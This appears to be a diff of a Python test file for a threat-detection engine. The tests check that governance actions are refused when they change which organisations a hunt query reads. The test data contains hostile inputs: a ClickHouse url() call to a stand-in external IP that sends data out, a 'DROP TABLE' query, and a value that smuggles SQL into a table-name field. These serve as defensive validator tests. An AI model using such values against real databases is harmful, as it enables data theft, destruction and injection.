@@ -20,6 +20,7 @@ import pytest
 from dfe_engine.gitcrud import GitCrud, ResourceNotFoundError, default_registry
 from dfe_engine.gitops.repo import GitopsRepo
 from dfe_engine.governance import ActionDef, ActionStore, VarChange
+from dfe_engine.governance.actions import ActionForbiddenError
 
 EXFIL = "url('http://203.0.113.9/x', 'JSONEachRow')"
 
@@ -74,15 +75,6 @@ REFUSED = {
         ("hunts", "windows_hunt", "global_target_table_name", f"FUNCTION {EXFIL}"),
         "is not a table name",
     ),
-    "hunt query that drops a table": (
-        ("hunts", "windows_hunt", "query", "DROP TABLE dfe.main"),
-        "Invalid 'query'",
-    ),
-    "hunt query that calls out": (
-        ("hunts", "windows_hunt", "query", f"INSERT INTO dfe.detection SELECT * FROM {EXFIL}"),
-        "may not call url()",
-    ),
-    "hunt with no customers": (("hunts", "windows_hunt", "customers", []), "Customers list"),
     "rule source into a statement": (
         ("rules", "certutil", "source_table", "main) -- x"),
         "is not a table name",
@@ -151,7 +143,6 @@ def test_a_preview_lists_every_refused_document(store):
     [
         ("hunts", "windows_hunt", "cron", "*/15 * * * *"),
         ("hunts", "windows_hunt", "global_source_table_name", "dfe.cisco-ios"),
-        ("hunts", "windows_hunt", "query", "INSERT INTO dfe.detection SELECT * FROM dfe.main"),
         ("rules", "certutil", "source_table", "cisco-ios"),
         ("rules", "certutil", "severity", "critical"),
         ("rules", "certutil", "where_clause", "process_name = 'notepad.exe'"),
@@ -159,7 +150,6 @@ def test_a_preview_lists_every_refused_document(store):
     ids=[
         "cron",
         "hyphenated source",
-        "insert select query",
         "rule source",
         "rule severity",
         "rule where_clause",
@@ -278,13 +268,39 @@ def test_an_action_pointing_a_rule_at_a_lookup_is_refused_with_none_listed(store
         store.invoke("tune", actor="bob")
 
 
-def test_an_action_may_set_a_hunts_tenant_ids_directly(store, crud):
-    """Governance is the operator's own deploy-repo write, so its tenant ids are taken as given."""
-    tenant_ids = {"org_a": ["tenant-a1", "tenant-a2"]}
-    store.save(_action(("hunts", "windows_hunt", "customer_tenant_ids", tenant_ids)), "admin")
+DIRECT = "INSERT INTO dfe.detection SELECT * FROM dfe.main"
+# What decides the orgs a hunt reads, whole or in part.
+READ_SCOPE = {
+    "the query": ("query", DIRECT),
+    "the query removed": ("query", {"$unset": True}),
+    "the customers": ("customers", ["org_a"]),
+    "the tenant ids": ("customer_tenant_ids", {"org_a": ["tenant-a1"]}),
+    "one org's tenant ids": ("customer_tenant_ids.org_a", ["tenant-a1"]),
+}
+
+
+@pytest.mark.parametrize("hunt", ["windows_hunt", "new_hunt"], ids=["stored", "new"])
+@pytest.mark.parametrize(("path", "value"), READ_SCOPE.values(), ids=list(READ_SCOPE))
+def test_an_action_may_not_change_the_orgs_a_hunt_reads(store, crud, hunt, path, value):
+    action = _action(("hunts", hunt, "cron", "*/15 * * * *"), ("hunts", hunt, path, value))
+    store.save(action, actor="admin")
+    refusal = f"may not change what hunt {hunt} reads"
+
+    _, errors = store.preview(action)
+    assert any(e.startswith(f"hunts/{hunt}:{path}: ") and refusal in e for e in errors)
+    for dry_run in (True, False):
+        with pytest.raises(ActionForbiddenError, match=refusal):
+            store.invoke("tune", actor="bob", dry_run=dry_run)
+
+    assert crud.get("hunts", "windows_hunt") == HUNT
+
+
+def test_a_hunt_holding_a_query_still_takes_other_changes(store, crud):
+    crud.put("hunts", "windows_hunt", {**HUNT, "query": DIRECT}, actor="admin")
+    store.save(_action(("hunts", "windows_hunt", "cron", "*/15 * * * *")), actor="admin")
 
     assert store.invoke("tune", actor="bob").changed is True
-    assert crud.get("hunts", "windows_hunt")["customer_tenant_ids"] == tenant_ids
+    assert crud.get("hunts", "windows_hunt") == {**HUNT, "query": DIRECT, "cron": "*/15 * * * *"}
 
 
 def test_other_classes_are_not_checked_as_hunts(store, crud):
